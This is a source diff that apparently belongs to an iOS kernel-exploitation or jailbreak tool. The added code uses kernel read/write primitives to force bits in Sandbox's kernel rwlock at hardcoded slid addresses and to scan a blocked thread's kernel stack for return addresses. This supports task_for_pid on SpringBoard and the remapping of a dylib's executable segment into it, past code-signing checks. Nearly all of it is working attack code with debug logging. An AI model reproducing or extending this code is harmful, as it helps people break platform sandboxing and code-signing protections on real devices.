@@ -2924,6 +2924,129 @@ static BOOL EPTryLocalExecInSpringBoard(TCKernel *kernel, uint64_t scratch,
     return NO;
 }
 
+/* Hold Sandbox's duplicate-report rwlock while SpringBoard runs
+ * task_for_pid; the target thread blocks inside sb_event (0xa879898 + slide)
+ * with its kernel stack parked, so a helper thread can read its kernel stack
+ * and find which sb_event caller return address is live. Then unlock. */
+typedef struct {
+    uint64_t targetThread;
+    uint64_t lockAddr;
+    uint64_t msgAddr;
+    uint64_t slide;
+} EPSBLockCtx;
+static EPSBLockCtx gEPSBLockCtx;
+static pthread_t gEPSBLockThread;
+static BOOL gEPSBLockThreadStarted = NO;
+
+static void *EPSBLockHelper(void *arg) {
+    EPSBLockCtx *ctx = (EPSBLockCtx *)arg;
+    TCKernel *kernel = TCKernel.shared;
+    usleep(450000);
+    uint64_t ksRaw = 0, kspRaw = 0;
+    if (!EPRead(kernel, ctx->targetThread + 0x150, &ksRaw, 8)) {
+        TCTweakCoreWatcherLog(@"EPSBLOCK kstack unreadable");
+        goto unlock;
+    }
+    uint64_t kstack = EPNormalizePointer(ksRaw);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSBLOCK thread=0x%llx kstackRaw=0x%llx norm=0x%llx",
+        (unsigned long long)ctx->targetThread,
+        (unsigned long long)ksRaw, (unsigned long long)kstack]);
+    if (!EPIsKernelPointer(kstack) ||
+        !EPRead(kernel, kstack + 0x60, &kspRaw, 8)) {
+        TCTweakCoreWatcherLog(@"EPSBLOCK kernelSP unreadable");
+        goto unlock;
+    }
+    uint64_t ksp = EPNormalizePointer(kspRaw);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSBLOCK kspRaw=0x%llx norm=0x%llx",
+        (unsigned long long)kspRaw, (unsigned long long)ksp]);
+    if (EPIsKernelPointer(ksp)) {
+        uint64_t base = ksp & ~0x3fffULL;
+        uint8_t *buf = malloc(0x4000);
+        if (buf) {
+            BOOL readOK = YES;
+            for (size_t off = 0; off < 0x4000; off += 0x1000) {
+                if (!EPRead(kernel, base + off, buf + off, 0x1000)) {
+                    TCTweakCoreWatcherLog([NSString stringWithFormat:
+                        @"EPSBLOCK stack read fail off=0x%zx", off]);
+                    readOK = NO;
+                    break;
+                }
+            }
+            if (readOK) {
+                uint64_t cands[4] = {
+                    0xfffffe000a856c48ULL + ctx->slide,
+                    0xfffffe000a857e90ULL + ctx->slide,
+                    0xfffffe000a86689cULL + ctx->slide,
+                    0xfffffe000a86fdf4ULL + ctx->slide
+                };
+                unsigned hits = 0;
+                const uint64_t *words = (const uint64_t *)buf;
+                for (size_t i = 0; i < 0x4000 / 8; ++i) {
+                    uint64_t v = words[i];
+                    int which = -1;
+                    for (int j = 0; j < 4; ++j) {
+                        if (v == cands[j]) { which = j; break; }
+                    }
+                    if (which < 0) continue;
+                    hits++;
+                    uint64_t slot = base + (uint64_t)i * 8;
+                    NSMutableString *dump = [NSMutableString string];
+                    for (int d = -12; d <= 8; ++d) {
+                        ssize_t idx = (ssize_t)i + d;
+                        if (idx < 0 || idx >= (ssize_t)(0x4000 / 8)) continue;
+                        if (d == -12) [dump appendFormat:@"%@",
+                            d * 8 < 0 ? @"" : @"+"];
+                        [dump appendFormat:@"%+d:0x%016llx ",
+                            d * 8, (unsigned long long)words[idx]];
+                    }
+                    TCTweakCoreWatcherLog([NSString stringWithFormat:
+                        @"EPSBLOCK hit idx=%d lr=0x%llx slot=0x%llx "
+                        @"soff=0x%zx spDelta=%lld %%sp=0x%llx",
+                        which, (unsigned long long)v,
+                        (unsigned long long)slot, i * 8,
+                        (long long)(slot - ksp),
+                        (unsigned long long)(slot & 0x3fffULL)]);
+                    TCTweakCoreWatcherLog([NSString stringWithFormat:
+                        @"EPSBLOCK dump slot=0x%llx %@", slot, dump]);
+                }
+                if (hits == 0) {
+                    NSMutableString *snip = [NSMutableString string];
+                    size_t center = (size_t)((ksp - base) & ~7ULL);
+                    size_t start = center > 0x100 ? center - 0x100 : 0;
+                    for (size_t o = start; o + 8 <= center + 0x100 && o < 0x4000;
+                         o += 8) {
+                        [snip appendFormat:@"%+zd:0x%016llx ",
+                            (ssize_t)o - (ssize_t)center,
+                            (unsigned long long)*(uint64_t *)(buf + o)];
+                    }
+                    TCTweakCoreWatcherLog([NSString stringWithFormat:
+                        @"EPSBLOCK nohit ksp=0x%llx snip=%@", ksp, snip]);
+                }
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPSBLOCK scan base=0x%llx kspOff=0x%llx hits=%u",
+                    (unsigned long long)base,
+                    (unsigned long long)(ksp - base), hits]);
+            }
+            free(buf);
+        }
+    }
+unlock:
+    {
+        uint64_t zero = 0;
+        (void)[kernel writeBuffer:ctx->msgAddr input:&zero size:8];
+        uint32_t lw = [kernel read32OrZero:ctx->lockAddr + 8];
+        uint32_t cleared = lw & ~0x10000u;
+        (void)[kernel writeBuffer:ctx->lockAddr + 8 input:&cleared size:4];
+        uint32_t back = [kernel read32OrZero:ctx->lockAddr + 8];
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPSBLOCK unlock lw=0x%x -> 0x%x back=0x%x",
+            lw, cleared, back]);
+    }
+    return NULL;
+}
+
 /* Cross-task executable remap test: remap TweakCoreHook.dylib's __TEXT
  * segment from Hvrizxn into SpringBoard via mach_vm_remap (no file_check_mmap
  * / F_CHECK_LV hook in this path). Requires a task port for Hvrizxn obtained
@@ -3152,6 +3275,37 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
             }
         }
     }
+    {
+        uint64_t targetThread = krw_duo_general_target_thread();
+        if (targetThread) {
+            uint64_t lockAddr = 0xfffffe000b855000ULL + kernel.kernelSlide;
+            uint64_t msgAddr = 0xfffffe000b855020ULL + kernel.kernelSlide;
+            uint32_t lw = [kernel read32OrZero:lockAddr + 8];
+            uint32_t nw = lw | 0x00410000u;
+            uint64_t zero = 0;
+            (void)[kernel writeBuffer:msgAddr input:&zero size:8];
+            BOOL wrote = [kernel writeBuffer:lockAddr + 8 input:&nw size:4];
+            uint32_t back = [kernel read32OrZero:lockAddr + 8];
+            TCTweakCoreWatcherLog([NSString stringWithFormat:
+                @"EPSBLOCK lock addr=0x%llx msg=0x%llx lw=0x%x nw=0x%x "
+                @"wrote=%d back=0x%x thread=0x%llx",
+                (unsigned long long)lockAddr, (unsigned long long)msgAddr,
+                lw, nw, wrote, back, (unsigned long long)targetThread]);
+            if (wrote && back == nw) {
+                gEPSBLockCtx.targetThread = targetThread;
+                gEPSBLockCtx.lockAddr = lockAddr;
+                gEPSBLockCtx.msgAddr = msgAddr;
+                gEPSBLockCtx.slide = kernel.kernelSlide;
+                int pr = pthread_create(&gEPSBLockThread, NULL,
+                                        EPSBLockHelper, &gEPSBLockCtx);
+                gEPSBLockThreadStarted = (pr == 0);
+                TCTweakCoreWatcherLog([NSString stringWithFormat:
+                    @"EPSBLOCK helper pthread_create=%d", pr]);
+            }
+        } else {
+            TCTweakCoreWatcherLog(@"EPSBLOCK targetThread=0");
+        }
+    }
     NSError *tfpErr = nil;
     uint64_t tfpArgs[8] = {(uint64_t)sbTaskPort,
         (uint64_t)(uint32_t)selfPid, scratch, 0, 0, 0, 0, 0};
@@ -3160,6 +3314,10 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
     BOOL tfpOK = krw_duo_general_call_name("task_for_pid", tfpArgs,
                                            &tfpRet, &tfpErr);
     EPLogMsgbufDelta(kernel, mbDuoTfp, @"EPREMAP_TFPDUO");
+    if (gEPSBLockThreadStarted) {
+        pthread_join(gEPSBLockThread, NULL);
+        gEPSBLockThreadStarted = NO;
+    }
     uint32_t hvPort = 0;
     BOOL hvOK = krw_duo_general_read(scratch, &hvPort, sizeof(hvPort), &e);
     uint32_t tfpCode = tfpOK ? (uint32_t)tfpRet : 0xffffffffu;
